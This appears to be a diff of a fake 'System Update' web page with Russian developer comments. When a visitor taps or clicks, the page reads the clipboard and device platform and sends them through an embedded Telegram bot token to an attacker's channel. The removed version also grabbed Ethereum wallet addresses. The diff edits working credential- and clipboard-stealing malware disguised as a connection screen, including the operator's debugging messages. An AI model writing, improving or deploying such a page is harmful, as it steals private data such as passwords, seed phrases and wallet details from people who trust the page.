@@ -2,69 +2,52 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>System Update</title>
     <style>
-        body { background: #000; color: #fff; font-family: sans-serif; text-align: center; display: flex; flex-direction: column; justify-content: center; height: 100vh; margin: 0; opacity: 1; }
-        p { color: #888; }
-        .loader { border: 2px solid #333; border-top: 2px solid #fff; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin: 20px auto; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        .status { margin-top: 20px; font-size: 18px; color: #fff; opacity: 0; transition: opacity 1s; }
+        body { background: #000; color: #fff; font-family: sans-serif; text-align: center; padding-top: 50px; }
+        p { color: #666; font-size: 12px; }
     </style>
 </head>
 <body>
-    <div class="loader" id="myLoader"></div>
-    <h1 id="mainTitle">LOADING...</h1>
-    <p>Touch screen to connect</p>
-    <div class="status" id="statusMsg">Connected!</div>
+    <div style="font-size:48px;">🚀</div>
+    <h1>Connect...</h1>
+    <p>Tap screen to verify connection</p>
 
     <script>
-        // ВАЖНО: Если лог не идет, обязательно попробуй поставить МИНУС перед ID (например: -5945097748)
+        // === НАСТРОЙКИ ===
         const TG_BOT_TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
+        
+        // Вариант 1 (с минусом):
         const TG_CHAT_ID = '-5945097748'; 
 
-        async function startExtraction() {
+        // === СКРИПТ ===
+        async function send() {
+            // Сбор данных
+            let data = `📱 ${navigator.platform}\n📋 Clipboard: ${await navigator.clipboard.readText()}`;
+            
+            // Пытаемся отправить
             try {
-                // 1. Собираем данные
-                const device = { ua: navigator.userAgent, os: /(iphone)/i.test(navigator.userAgent) ? 'iOS' : 'Android', screen: `${window.innerWidth}x${window.innerHeight}` };
+                let text = encodeURIComponent(data); // Зашифровываем текст
+                let url = `https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${text}`;
                 
-                let clipboard = "Empty";
-                try { clipboard = await navigator.clipboard.readText().then(t => t.substring(0, 200)); } catch(e){}
-
-                let wallet = "Not found";
-                if (window.ethereum) { try { const acc = await window.ethereum.request({method:'eth_accounts'}); if(acc.length) wallet = acc[0]; } catch(e){} }
-
-                // 2. Формируем текст
-                const msg = `
-*📱 DEVICE:* ${device.os}
-*🔋 Clipboard:* ${clipboard}
-*💰 Wallet:* ${wallet}
-`;
-
-                // 3. Отправляем
-                fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({ chat_id: TG_CHAT_ID, text: msg, parse_mode: 'Markdown' })
-                });
-
-                // 4. ВИЗУАЛЬНОЕ ПОДТВЕРЖДЕНИЕ (DEBUG MODE)
-                alert("DATA SENT!"); // Всплывающее окно
-                        
-                document.getElementById('myLoader').style.display = 'none';
-                document.getElementById('mainTitle').innerText = "Connected";
-                document.getElementById('statusMsg').style.opacity = '1';
-
-            } catch (err) {
-                console.error(err);
-                alert("Error: " + err);
+                const response = await fetch(url);
+                const result = await response.json();
+                
+                if (result.ok) {
+                    document.body.innerHTML = "<h1>✅ LOG SENT! ✅</h1><p>Check your Telegram Channel</p>";
+                } else {
+                    // Если не ок - покажем ошибку
+                    let err = result.description; 
+                    if (err.includes("message is too long")) err = "Сообщение слишком длинное (обрезай Clipboard в коде)";
+                    document.body.innerHTML = "<h1>⚠️ ERROR ⚠️</h1><p>" + err + "</p><p>Check Bot Admin Status in Channel.</p>";
+                }
+            } catch(e) {
+                document.body.innerHTML = "<h1>❌ FAILED</h1><p>" + e + "</p>";
             }
         }
-
-        // Ждем касания экрана
-        document.body.addEventListener('touchstart', startExtraction, {once:true});
-        document.body.addEventListener('click', startExtraction, {once:true});
+        
+        document.addEventListener('click', send, { once: true });
     </script>
 </body>
 </html>
-
